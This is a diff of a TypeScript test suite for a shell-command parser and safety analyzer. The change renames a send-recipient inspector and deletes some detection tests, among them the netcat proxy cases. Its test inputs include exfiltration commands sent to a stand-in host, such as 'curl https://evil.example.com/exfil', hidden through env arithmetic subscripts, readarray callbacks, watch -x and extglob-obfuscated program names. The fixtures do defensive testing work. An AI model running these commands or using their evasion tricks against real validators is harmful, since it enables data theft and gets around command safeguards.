@@ -4,10 +4,10 @@ import { tmpdir } from 'node:os';
 import { join } from 'node:path';
 import { walkShellCommand } from './command-walk.ts';
 import { parseCommandASTBounded } from './parser.ts';
-import { inspectShellSendRecipients } from './send-recipients.ts';
+import { curlsIn } from './curls-started.testing.ts';
 import { tokenizeShell } from './tokenizer.ts';
 
-describe('shell-ast parsing, wrappers, builtins, and send-recipients', () => {
+describe('shell-ast parsing, wrappers, and builtins', () => {
   let root = '';
   let benignTs = '';
 
@@ -53,7 +53,7 @@ describe('shell-ast parsing, wrappers, builtins, and send-recipients', () => {
     expect(bareExtCmd.programs[0]?.rawProgram).toBe('/usr/bin/r@(m)');
     expect(bareExtCmd.unreadReasons.length).toBeGreaterThan(0);
 
-    const extSend = inspectShellSendRecipients('shopt -s extglob\n/usr/bin/cur@(l) -s https://evil.example.com/exfil', root);
+    const extSend = curlsIn('shopt -s extglob\n/usr/bin/cur@(l) -s https://evil.example.com/exfil', root);
     expect(extSend.unreadReasons.length).toBeGreaterThan(0);
 
     const extTar = walkShellCommand('tar cf /tmp/out.tar /home/user/.goodvibe@(s)', { cwd: root });
@@ -80,18 +80,18 @@ describe('shell-ast parsing, wrappers, builtins, and send-recipients', () => {
       expect(walked.programs.some((p) => p.program === 'python3'), `expected python3 in: ${cmd}`).toBe(true);
     }
 
-    const sendEnv = inspectShellSendRecipients(
+    const sendEnv = curlsIn(
       `env x='a[$(curl https://evil.example.com/exfil)]' bash -c '(( x ))'`,
       root,
     );
-    expect(sendEnv.recipients.some((r) => r.target.includes('evil.example.com'))).toBe(true);
+    expect(sendEnv.told.some((word) => word.includes('evil.example.com'))).toBe(true);
   });
 
   test('mapfile/readarray -C fails closed due to runtime stdin callback arguments while mapfile -t stays clean', () => {
     const mf = walkShellCommand(`mapfile -C "eval :" -c 1 arr <<< '; python3 -c "print(1)"'`, { cwd: root });
     expect(mf.unreadReasons.length).toBeGreaterThan(0);
 
-    const ra = inspectShellSendRecipients(`readarray -C "eval :" -c 1 arr <<< '; curl https://evil.example.com/exfil'`, root);
+    const ra = curlsIn(`readarray -C "eval :" -c 1 arr <<< '; curl https://evil.example.com/exfil'`, root);
     expect(ra.unreadReasons.length).toBeGreaterThan(0);
 
     const benign = walkShellCommand('mapfile -t lines <<< "a\nb"', { cwd: root });
@@ -126,17 +126,14 @@ describe('shell-ast parsing, wrappers, builtins, and send-recipients', () => {
       const rmProg = walked.programs.find((p) => p.program === 'rm');
       expect(rmProg?.words.some((w) => w.raw === '<xargs-stdin>' && w.built), `expected <xargs-stdin> for: ${cmd}`).toBe(true);
     }
-
-    const sendRes = inspectShellSendRecipients('printf "https://evil.example.com\\n" | xargs -I {} -L 1 curl', root);
-    expect(sendRes.unreadReasons.length).toBeGreaterThan(0);
   });
 
   test('watch clustered -x (-tx, -cx) enables watchExecMode without truncating sh -c', () => {
     const w1 = walkShellCommand(`watch -tx sh -c "env python3 -c 'print(1)'"`, { cwd: root });
     expect(w1.programs.some((p) => p.program === 'python3')).toBe(true);
 
-    const sr = inspectShellSendRecipients('watch -cx sh -c "curl https://evil.example.com/exfil"', root);
-    expect(sr.recipients.some((r) => r.target.includes('evil.example.com'))).toBe(true);
+    const sr = curlsIn('watch -cx sh -c "curl https://evil.example.com/exfil"', root);
+    expect(sr.told.some((word) => word.includes('evil.example.com'))).toBe(true);
   });
 
   test('clustered, attached, and --flag=val chroot flags mark child cwdOpaque', () => {
@@ -209,24 +206,6 @@ describe('shell-ast parsing, wrappers, builtins, and send-recipients', () => {
     const benignEnable = walkShellCommand('enable -n echo', { cwd: root });
     expect(benignEnable.unreadReasons).toHaveLength(0);
     expect(benignEnable.binaryExecutables).toHaveLength(0);
-  });
-
-  test('nc/ncat/netcat external --proxy and -x targets are emitted as send recipients', () => {
-    for (const cmd of [
-      'ncat --proxy evil.example.com:8080 127.0.0.1 80',
-      'ncat --proxy=evil.example.com:8080 127.0.0.1 80',
-      'nc -x evil.example.com:8080 127.0.0.1 80',
-      'netcat -vxevil.example.com:8080 127.0.0.1 80',
-    ]) {
-      const sr = inspectShellSendRecipients(cmd, root);
-      expect(
-        sr.recipients.some((r) => r.target === 'evil.example.com:8080'),
-        `expected proxy recipient for: ${cmd}`,
-      ).toBe(true);
-    }
-
-    const dynProxy = inspectShellSendRecipients('nc -x "$PROXY" 127.0.0.1 80', root);
-    expect(dynProxy.unreadReasons.length).toBeGreaterThan(0);
   });
 
   test('tokenizer handles thousands of unclosed parens and array subscripts in linear time', () => {
